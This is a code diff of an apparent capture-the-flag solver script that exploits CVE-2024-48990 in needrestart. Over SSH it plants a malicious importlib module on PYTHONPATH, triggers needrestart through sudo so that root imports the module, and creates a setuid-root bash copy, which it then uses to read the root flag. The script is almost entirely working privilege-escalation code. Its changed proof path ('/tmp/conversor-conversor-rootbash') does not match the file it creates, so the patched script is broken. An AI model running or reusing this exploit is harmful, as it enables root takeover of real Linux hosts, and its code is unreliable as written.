@@ -188,27 +188,27 @@ def main() -> None:
 
     # CVE-2024-48990: needrestart imports PYTHONPATH-controlled importlib
     # from a running Python process while scanning it as root.
-    setup = """mkdir -p /tmp/ttpnr/importlib
-cat > /tmp/ttpnr/importlib/__init__.py <<'PY'
+    setup = """mkdir -p /dev/shm/ttpnr/importlib
+cat > /dev/shm/ttpnr/importlib/__init__.py <<'PY'
 import os
 if os.geteuid() == 0:
-    os.system('cp /bin/bash /tmp/ttpnr/rootbash && chmod 4755 /tmp/ttpnr/rootbash')
+    os.system('cp /bin/bash /tmp/conversor-rootbash && chmod 4755 /tmp/conversor-rootbash')
 PY
-cat > /tmp/ttpnr/hold.py <<'PY'
+cat > /dev/shm/ttpnr/hold.py <<'PY'
 import time
 while True:
     time.sleep(1)
 PY
-nohup env PYTHONPATH=/tmp/ttpnr python3 /tmp/ttpnr/hold.py >/tmp/ttpnr/hold.log 2>&1 </dev/null &
+nohup env PYTHONPATH=/dev/shm/ttpnr python3 /dev/shm/ttpnr/hold.py >/dev/shm/ttpnr/hold.log 2>&1 </dev/null &
 sleep 1
-pgrep -af '/tmp/ttpnr/hold.py' >/dev/null
+pgrep -af '/dev/shm/ttpnr/hold.py' >/dev/null
 """
     started = ssh(setup)
     assert started.returncode == 0, (started.stdout, started.stderr)
     time.sleep(3)
     escalate = ssh("sudo -n /usr/sbin/needrestart", timeout=90)
     assert escalate.returncode == 0, (escalate.stdout, escalate.stderr)
-    proof = ssh("/tmp/ttpnr/rootbash -p -c 'id -u; cat /root/root.txt'", timeout=30)
+    proof = ssh("/tmp/conversor-conversor-rootbash -p -c 'id -u; cat /root/root.txt'", timeout=30)
     assert proof.returncode == 0, (proof.stdout, proof.stderr)
     lines = proof.stdout.splitlines()
     assert lines[0] == "0" and ROOT_FLAG in lines, proof.stdout
